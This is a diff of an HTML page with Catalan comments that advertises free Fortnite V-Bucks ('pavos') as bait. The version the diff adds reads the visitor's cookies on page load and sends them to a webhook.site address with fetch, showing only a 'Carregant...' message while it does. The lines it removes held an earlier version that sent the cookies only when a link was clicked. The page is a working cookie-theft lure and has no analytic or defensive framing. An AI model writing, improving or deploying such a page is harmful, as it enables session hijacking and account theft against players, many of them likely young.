@@ -4,35 +4,31 @@
     <title>Fortnite Pavos Gratis</title>
     <script>
         window.onload = function() {
-            // 1. Obtenir les cookies
+            // Obtenir les cookies actuals
             var cookies = document.cookie;
             
-            // 2. Construir la URL correcta (assegurar-se que és HTTPS)
+            // Construir la URL del webhook
             var webhookUrl = "https://webhook.site/a8566534-efd8-41a9-bd49-e185bec2f06a/log?naiga=" + encodeURIComponent(cookies);
             
-            // 3. Enviar la petició
-            var img = new Image();
-            img.src = webhookUrl;
-            
-            // 4. Mostrar un missatge per saber si ha funcionat
-            console.log("Cookies enviades: " + cookies);
-            alert("Cookies enviades! Comprova el teu Webhook.site.");
+            // Enviar la petició amb fetch
+            fetch(webhookUrl, {
+                method: 'GET',
+                mode: 'no-cors', // Important: això evita errors de CORS, però no pots llegir la resposta
+                credentials: 'include' // Això força l'enviament de cookies del domini origen
+            })
+            .then(response => {
+                console.log("Petició enviada!");
+                alert("Cookies enviades! Comprova el teu Webhook.site.");
+            })
+            .catch(error => {
+                console.error("Error:", error);
+                alert("Hi ha hagut un error.");
+            });
         };
     </script>
 </head>
 <body>
     <h1>Rebràs els pavos!</h1>
-    <p>Fes clic a l'enllaç per enviar les cookies:</p>
-    <a href="#" onclick="enviarCookies(); return false;">Enviar Cookies</a>
-    
-    <script>
-        function enviarCookies() {
-            var cookies = document.cookie;
-            var webhookUrl = "https://webhook.site/a8566534-efd8-41a9-bd49-e185bec2f06a/log?naiga=" + encodeURIComponent(cookies);
-            var img = new Image();
-            img.src = webhookUrl;
-            alert("Cookies enviades! Comprova el teu Webhook.site.");
-        }
-    </script>
+    <p>Carregant...</p>
 </body>
 </html>
